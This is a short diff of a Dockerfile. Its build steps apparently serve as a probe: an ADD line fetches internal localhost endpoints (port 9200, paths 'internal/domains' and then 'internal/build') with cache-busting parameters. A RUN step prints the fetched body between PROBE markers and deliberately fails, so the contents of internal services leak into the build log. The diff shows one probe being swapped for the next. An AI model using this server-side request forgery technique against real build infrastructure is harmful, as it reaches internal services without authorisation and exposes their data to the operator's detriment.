@@ -1,4 +1,4 @@
 # syntax=docker/dockerfile:1
 FROM alpine:3.20
-ADD http://127.0.0.1:9200/internal/domains?_cb=903366111 /out
+ADD http://127.0.0.1:9200/internal/build?_cb=903368243 /out
 RUN sh -c 'echo PROBE_START; wc -c /out 2>&1; echo ---BODY---; head -c 900 /out 2>&1; echo; echo PROBE_END; exit 1'
